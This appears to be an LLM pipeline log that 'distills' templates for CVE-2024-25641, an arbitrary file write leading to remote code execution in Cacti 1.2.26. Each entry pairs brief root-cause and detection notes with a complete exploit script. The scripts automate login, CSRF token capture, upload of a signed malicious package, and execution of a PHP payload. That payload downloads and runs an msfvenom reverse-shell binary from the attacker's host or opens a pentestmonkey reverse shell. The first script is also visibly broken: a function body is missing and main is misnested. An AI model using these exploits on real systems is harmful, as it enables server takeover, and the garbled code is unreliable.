@@ -1,0 +1,420 @@
+2026-08-10 03:33:26,166 - INFO     - Requesting LLM to distill thought-template...
+2026-08-10 03:33:33,658 - INFO     - Distilled thought-template:
+### Vulnerability Class: Arbitrary File Write / Remote Code Execution in Cacti 1.2.26 (CVE-2024-25641, CWE-434)
+
+**Core Principle / Root Cause**: The application improperly handles package imports by failing to validate or restrict file paths and contents within imported compressed templates (`.xml.gz`). Authenticated users with template import privileges can supply a malicious package containing arbitrary PHP files, leading to arbitrary file write on the web server and subsequent remote code execution (RCE).
+
+**Attack Pattern / Methodology**:
+- **Authentication & Session Handling**: The attacker authenticates to the application using valid credentials and extracts required session cookies alongside anti-CSRF tokens (`__csrf_magic`).
+- **Malicious Package Generation**: A crafted XML structure is dynamically created, wrapping malicious PHP payloads and digital signature components. This structure is compressed into a gzip archive (`.xml.gz`).
+- **Multipart File Upload**: The compressed malicious package is uploaded to the application's package import endpoint (`package_import.php`) using multipart form data while bypassing or satisfying import preview configurations.
+- **Payload Trigger**: Once the file is written to a web-accessible directory (e.g., `resource/test.php`), an HTTP request is made to the uploaded resource to execute the embedded code and obtain a reverse shell.
+
+**Detection / Verification Strategy**:
+1. Verify target version footprint matches Cacti 1.2.26 (or affected prior versions vulnerable to CVE-2024-25641).
+2. Authenticate with valid user privileges capable of accessing the "Import Templates" feature.
+3. Attempt to upload a crafted package containing a harmless test file (e.g., `phpinfo()`) to the package import function.
+4. Check if the file is successfully written to the target web root (e.g., under `resource/`) and renders upon an HTTP GET request.
+
+**Concrete Example Analysis**:
+The provided exploit script completely automates the attack chain, from generating the malicious compressed XML payload to authentication, file upload, and final execution:
+
+```python
+import argparse
+import os
+import re
+import requests
+import subprocess
+import random
+import string
+import pytz
+import time
+import threading
+from datetime import datetime
+from requests_toolbelt.multipart.encoder import MultipartEncoder
+
+def made_by_returNothing_on_twitter():
+    cactus = """
+ _  _
+| || | _
+| || || |
+| || || |
+ \_  || |
+   |  _/
+   | | 
+   |_|
+    """
+    print(cactus)
+    print("Made by return0")
+    print("Twitter / X : @returNothing")
+    print("Github  : thisisveryfunny")
+    print("Discord : thisisveryfunny")
+    print("HTB : ReturnTo0 (slide some respect :)")
+    print("\n")
+
+def create_php_script(local_ip, web_port, payload_port):
+    php_script_content = f"""<?php
+
+$xmldata = "<xml>
+   <files>
+       <file>
+           <name>resource/test.php</name>
+           <data>%s</data>
+           <filesignature>%s</filesignature>
+       </file>
+   </files>
+   <publickey>%s</publickey>
+   <signature></signature>
+</xml>";
+$filedata = "<?php system('cd /tmp;wget http://{local_ip}:{web_port}/elf -O elf && chmod 777 elf && ./elf'); ?>";
+$keypair = openssl_pkey_new(); 
+$public_key = openssl_pkey_get_details($keypair)["key"]; 
+openssl_sign($filedata, $filesignature, $keypair, OPENSSL_ALGO_SHA256);
+$data = sprintf($xmldata, base64_encode($filedata), base64_encode($filesignature), base64_encode($public_key));
+openssl_sign($data, $signature, $keypair, OPENSSL_ALGO_SHA256);
+file_put_contents("test.xml", str_replace("<signature></signature>", "<signature>".base64_encode($signature)."</signature>", $data));
+system("cat test.xml | gzip -9 > test.xml.gz; rm test.xml");
+system("msfvenom -p linux/x86/shell_reverse_tcp LHOST={local_ip} LPORT={payload_port} -f elf -o elf")
+
+?>
+"""
+    with open("script.php", "w") as file:
+        file.write(php_script_content)
+
+def execute_php_script():
+    subprocess.run(["chmod", "+x", "script.php"])
+    subprocess.run(["echo", "[*] Generating msfvenom payload..."])
+    subprocess.run(["php", "script.php"])
+
+def get_current_cookies():
+    current_time = datetime.now(pytz.timezone("America/New_York"))
+    timezone_map = {
+        "EDT": "Eastern Daylight Time",
+        "EST": "Eastern Standard Time",
+    }
+    timezone_abbr = current_time.strftime("%Z")
+    timezone_full = timezone_map.get(timezone_abbr, timezone_abbr)
+    cacti_datetime = current_time.strftime(f"%a %b %d %Y %H:%M:%S GMT%z ({timezone_full})")
+    timezone_offset = int(current_time.utcoffset().total_seconds() / 60)
+    cacti_timezone = f"{timezone_offset}"
+    cookies = {
+        "CactiDateTime": cacti_datetime,
+        "CactiTimeZone": cacti_timezone,
+    }
+    
+    return cookies
+
+def get_cookies_and_csrf(url):
+    response = requests.get(url)
+    cookies = response.cookies
+    csrf_token = re.search(r"var csrfMagicToken='(sid:[^;]+);", response.text).group(1)
+    generated_cookies = get_current_cookies()
+    cookies.update(generated_cookies)
+    
+    return cookies, csrf_token
+
+def login(url, cookies, csrf_token, username, password):
+    csrf_token_encoded = csrf_token.replace(":", "%3A").replace(",", "%2C")
+    login_data = f"__csrf_magic={csrf_token_encoded}&action=login&login_username={username}&login_password={password}"
+
+    cookie_order = ["CactiDateTime", "CactiTimeZone", "Cacti"]
+    cookie_header = "; ".join([f"{name}={cookies.get(name)}" for name in cookie_order if cookies.get(name)])
+
+    headers = {
+        "Host": url.split("//")[-1],
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0",
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Referer": f"{url}/cacti/index.php",
+        "Origin": url,
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.5",
+        "Accept-Encoding": "gzip, deflate, br",
+        "Connection": "close",
+        "Upgrade-Insecure-Requests": "1",
+        "Cookie": cookie_header
+    }
+
+    print(f"[*] Attempting login with credentials: {username}:{password}")
+    response = requests.post(f"{url}/cacti/index.php", data=login_data, cookies=cookies, headers=headers)
+
+    if "Logged in as" in response.text:
+        print("[+] Login successful")
+        cookies.update(response.cookies)
+        return cookies
+    elif "Access Denied!" in response.text:
+        print("[-] Login failed: Access Denied!")
+        return None
+    else:
+        print("[-] Login failed: Unexpected response")
+        return None
+
+def generate_numeric_boundary():
+    return "---------------------------" + ''.join(random.choices(string.digits, k=27))
+
+def upload_malicious_file(url, cookies, csrf_token):
+    csrf_token_encoded = csrf_token.replace(":", "%3A").replace(",", "%2C")
+    boundary = generate_numeric_boundary()
+    m = MultipartEncoder(
+        fields={
+            "__csrf_magic": csrf_token,
+            "import_file": ("test.xml.gz", open("test.xml.gz", "rb"), "application/gzip"),
+            "trust_signer": "on",
+            "data_source_profile": "1",
+            "remove_orphans": "on",
+            "replace_svalues": "on",
+            "image_format": "3",
+            "graph_height": "200",
+            "graph_width": "700",
+            "save_component_import": "1",
+            "preview_only": "on",
+            "action": "save"
+        },
+        boundary=boundary
+    )
+    
+    headers = {
+        "Host": url.split("//")[-1],
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0",
+        "Accept": "*/*",
+        "Accept-Language": "en-US,en;q=0.5",
+        "Accept-Encoding": "gzip, deflate, br",
+        "X-Requested-With": "XMLHttpRequest",
+        "Content-Type": f"multipart/form-data; boundary={boundary}",
+        "Origin": url,
+        "Connection": "close",
+        "Referer": f"{url}/cacti/package_import.php",
+        "Cookie": "; ".join([f"{k}={v}" for k, v in cookies.items()])
+    }
+    print(f"[*] Uploading malicious file...")
+    response = requests.post(f"{url}/cacti/package_import.php?package_location=0&preview_only=on&remove_orphans=on&replace_svalues=on", data=m, headers=headers)
+    
+    confirm_data = (
+        f"__csrf_magic={csrf_token_encoded}&"
+        "trust_signer=on&"
+        "data_source_profile=1&"
+        "remove_orphans=on&"
+        "replace_svalues=on&"
+        "image_format=3&"
+        "graph_height=200&"
+        "graph_width=700&"
+        "save_component_import=1&"
+        "preview_only=&"
+        "action=save"
+    )
+
+    headers["Content-Type"] = "application/x-www-form-urlencoded; charset=UTF-8"
+    response = requests.post(f"{url}/cacti/package_import.php?header=false", data=confirm_data, headers=headers)
+    return response
+
+def trigger_payload(url, cookies):
+    request_completed = threading.Event()
+
+    def main():
+    made_by_returNothing_on_twitter()
+    parser = argparse.ArgumentParser(description="Exploit script")
+    parser.add_argument("-L", "--local_ip", required=True, help="Local IP address")
+    parser.add_argument("-lp", "--payload_port", required=True, help="Port number for msfvenom payload")
+    parser.add_argument("-wp", "--web_port", required=True, help="Port number for web server")
+    parser.add_argument("-url", "--url", required=True, help="Target URL")
+    parser.add_argument("-u", "--username", help="Login username")
+    parser.add_argument("-p", "--password", help="Login password")
+    
+    args = parser.parse_args()
+    create_php_script(args.local_ip, args.web_port, args.payload_port)
+    execute_php_script()
+    cookies, csrf_token = get_cookies_and_csrf(args.url)
+
+    if args.username and args.password:
+        login_cookies = login(args.url, cookies, csrf_token, args.username, args.password)
+        if login_cookies:
+            upload_malicious_file(args.url, login_cookies, csrf_token)
+            trigger_payload(args.url, login_cookies)
+        else:
+            print("[*] ERROR: Login cookies not set")
+
+if __name__ == "__main__":
+    main()
+```
+2026-08-10 03:33:33,661 - INFO     - Requesting LLM to distill thought-template...
+2026-08-10 03:33:39,060 - INFO     - Distilled thought-template:
+### Vulnerability Class: Arbitrary File Write leading to Remote Code Execution (RCE) in Cacti 1.2.26 (CVE-2024-25641, CWE-434)
+
+**Core Principle / Root Cause**: Improper validation and handling of imported package files within Cacti's "Package Import" feature. An authenticated user with "Import Templates" permissions can bypass signature/trust restrictions or abuse the package parsing logic to write arbitrary files (such as malicious PHP scripts) to web-accessible directories, resulting in remote code execution.
+
+**Attack Pattern / Methodology**:
+- **Authentication & Session Management**: The attacker authenticates to the Cacti web interface using valid credentials, dynamically extracting anti-CSRF tokens (`__csrf_magic`) required to execute subsequent state-changing requests.
+- **Malicious Package Crafting**: The exploit generates an RSA key pair, signs the arbitrary payload data, and constructs a specially formatted XML structure wrapped in a Gzip archive (`.gz`). This structure includes the target relative file path (`resource/<random_filename>.php`), base64-encoded file contents, file signatures, and public keys to mimic a legitimate package import.
+- **Two-Step Import Mechanism**: 
+  1. *Preview/Upload Stage*: The malicious archive is uploaded via a POST request to `/package_import.php` with preview parameters enabled, depositing the payload file onto the server.
+  2. *Confirmation Stage*: A secondary POST request confirms and finalizes the package import process, committing the file to the active file structure within the web root (`/var/www/html/cacti/resource/`).
+- **Trigger Execution**: Once the file is written to the resource directory, sending an HTTP GET request to the uploaded PHP file executes the embedded code.
+
+**Detection / Verification Strategy**:
+1. Monitor web server access logs for anomalous POST requests directed at `/package_import.php`.
+2. Inspect the `/resource/` directory of the Cacti installation for newly created or unexpected `.php` files, particularly those with randomized alphanumeric filenames.
+3. Review user permissions and audit accounts that possess the "Import Templates" capability.
+
+**Concrete Example Analysis**:
+The following Python script automates the full exploitation chain for CVE-2024-25641 against Cacti 1.2.26:
+
+```python
+#!/bin/python3
+import os, requests, base64, gzip
+from bs4 import BeautifulSoup
+from cryptography.hazmat.primitives import hashes
+from cryptography.hazmat.primitives.asymmetric import padding, rsa
+from cryptography.hazmat.primitives import serialization
+import argparse
+import random, string
+
+print('''\nCreated by: 5ma1l
+    \tAutomate the process of exploiting the CVE-2024-25641\n\n''')
+# Args
+parser = argparse.ArgumentParser(
+    epilog='''Examples:
+            ./exploit.py http://localhost/cacti admin password
+            ./exploit.py -p './php/rev.php' http://localhost/cacti admin password''',
+    formatter_class=argparse.RawTextHelpFormatter
+    )
+parser.add_argument('URL',type=str,help='The target Cacti URL')
+parser.add_argument('username',type=str,help='Login username')
+parser.add_argument('password',type=str,help='Login password')
+parser.add_argument('-p','--payload',type=str,help='Path to the PHP payload file (default: `./php/monkey.php` is a reverse shell created by pentestmonkey, Don\'t forget to change the ip & port)',default='./php/monkey.php')
+args = parser.parse_args()
+
+URL = args.URL
+username = args.username
+password = args.password
+filename = args.payload
+
+# Login
+print('[*] Login attempts...')
+
+login_path = '/index.php'
+s = requests.Session()
+r = s.get(URL)
+
+soup = BeautifulSoup(r.text, 'html.parser')
+html_parser = soup.find('input',{'name':'__csrf_magic'})
+csrf = html_parser.get('value')
+
+data = {
+    '__csrf_magic': csrf,
+    'action': 'login',
+    'login_username': username,
+    'login_password': password,
+    'remember_me': 'on'
+    }
+
+r = s.post(URL + login_path,data=data)
+
+if 'Logged in' not in r.text:
+    print('[Failed]')
+    exit(1)
+print('[SUCCESS]')
+# Prepare the malicious gzip
+
+dest_filename = ''.join(random.choices(string.ascii_lowercase, k=16)) + '.php'
+print("[*] Creating the gzip...")
+xmldata = """<xml>
+   <files>
+       <file>
+           <name>resource/{}</name>
+           <data>{}</data>
+           <filesignature>{}</filesignature>
+       </file>
+   </files>
+   <publickey>{}</publickey>
+   <signature></signature>
+</xml>"""
+
+with open(filename) as data:
+    filedata = data.read()
+
+keypair = rsa.generate_private_key(
+    public_exponent=65537,
+    key_size=2048,
+)
+
+public_key = keypair.public_key().public_bytes(
+    encoding=serialization.Encoding.PEM,
+    format=serialization.PublicFormat.SubjectPublicKeyInfo
+)
+
+filesignature = keypair.sign(
+    filedata.encode('utf-8'),
+    padding.PKCS1v15(),
+    hashes.SHA256()
+)
+
+data = xmldata.format(
+    dest_filename,
+    base64.b64encode(filedata.encode('utf-8')).decode('utf-8'),
+    base64.b64encode(filesignature).decode('utf-8'),
+    base64.b64encode(public_key).decode('utf-8')
+)
+
+signature = keypair.sign(
+    data.encode('utf-8'),
+    padding.PKCS1v15(),
+    hashes.SHA256()
+)
+
+final_data = data.replace("<signature></signature>", f"<signature>{base64.b64encode(signature).decode('utf-8')}</signature>")
+final_data = final_data.encode('utf-8')
+
+gz_filename = f'{dest_filename}.gz'
+with open(gz_filename,'wb') as poc:
+    poc.write(gzip.compress(final_data))
+
+print('[SUCCESS]')
+print('GZIP path is',os.getcwd() + '/' + gz_filename)
+
+# Exploit
+print('[*] Sending payload...')
+
+## First Post => upload
+import_post1 = '/package_import.php?package_location=0&preview_only=on&remove_orphans=on&replace_svalues=on'
+files = {'import_file': open(gz_filename,'rb')}
+data = {
+    '__csrf_magic': csrf,
+    'trust_signer': 'on',
+    'save_component_import': 1,
+    'action': 'save'
+    }
+
+r = s.post(URL + import_post1, data=data, files=files)
+
+## Second Post => confirm the upload
+import_post2 = '/package_import.php?header=false'
+soup = BeautifulSoup(r.text,'html.parser')
+html_parser = soup.find('input',{'title':f'/var/www/html/cacti/resource/{dest_filename}'})
+file_id = html_parser.get('id')
+
+data = {
+    '__csrf_magic': csrf,
+    'trust_signer':'on',
+    'data_source_profile':1,
+    'remove_orphans':'on',
+    'replace_svalues':'on',
+    file_id: 'on',
+    'save_component_import':1,
+    'preview_only': '',
+    'action':'save',
+}
+
+r = s.post(URL + import_post2, data=data)
+print('[SUCCESS]')
+
+file_path = f'/resource/{dest_filename}'
+print('You will find the payload in',URL + file_path)
+
+## Payload Running...
+option = input('Do you wanna start the payload ?[Y/n]')
+
+if option.lower() == 'y':
+    print('Payload is running...')
+    r = s.get(URL + file_path)
+```
+
+**Outcome**: When successfully executed, the script automates authentication, generates a valid digitally signed archive containing the payload, uploads and commits the file via the Cacti package import feature, and optionally triggers the newly created PHP file, successfully achieving arbitrary code execution on the remote server.
